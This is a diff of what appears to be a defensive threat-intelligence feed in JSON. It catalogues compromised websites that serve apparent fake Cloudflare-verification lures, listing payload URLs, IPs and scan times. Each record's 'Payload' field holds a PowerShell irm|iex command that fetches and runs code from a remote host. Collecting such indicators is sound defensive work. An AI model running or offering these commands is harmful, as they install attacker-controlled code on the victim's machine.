@@ -1,5 +1,68 @@
 [
   {
+    "UrlDomain": "lcinform.fr",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/374ccd64802eab8e"
+    ],
+    "IP": [
+      "54.36.91.62"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/374ccd64802eab8e'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/374ccd64802eab8e"
+    ],
+    "ReportId": "cmxgymrn304970oml0v37x6ub",
+    "ScannedAt": "2026-12-10T02:50:55.034000+00:00"
+  },
+  {
+    "UrlDomain": "parcelasenchile.cl",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "162.241.61.254"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxgym7ja047q0oml1n3pmgml",
+    "ScannedAt": "2026-12-10T02:50:28.964000+00:00"
+  },
+  {
+    "UrlDomain": "apartmanineum.asabanka.ba",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "195.130.35.141"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxgylygk04720omla3hbw4qf",
+    "ScannedAt": "2026-12-10T02:50:17.206000+00:00"
+  },
+  {
     "UrlDomain": "siebercomputerconsulting.com",
     "DeliveryUrl": [
       "ter.megerebete.click",
@@ -8440,24 +8503,5 @@
     ],
     "ReportId": "cmxe6ndtv04ev0omlrutd1cmv",
     "ScannedAt": "2026-12-08T04:12:02.111000+00:00"
-  },
-  {
-    "UrlDomain": "cms-lmcv13.zaptest.nl",
-    "DeliveryUrl": [
-      "cloudflare-verlfy.com"
-    ],
-    "PayloadUrl": [
-      "https://cloudflare-verlfy.com/ki9ao4wpdn/c481ae6ac700245e"
-    ],
-    "IP": [
-      "84.22.106.85"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cloudflare-verlfy[.]com/ki9ao4wpdn/c481ae6ac700245e')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cloudflare-verlfy.com/ki9ao4wpdn/c481ae6ac700245e"
-    ],
-    "ReportId": "cmxe40saz049i0omlqi1tk1fl",
-    "ScannedAt": "2026-12-08T02:58:28.635000+00:00"
   }
 ]
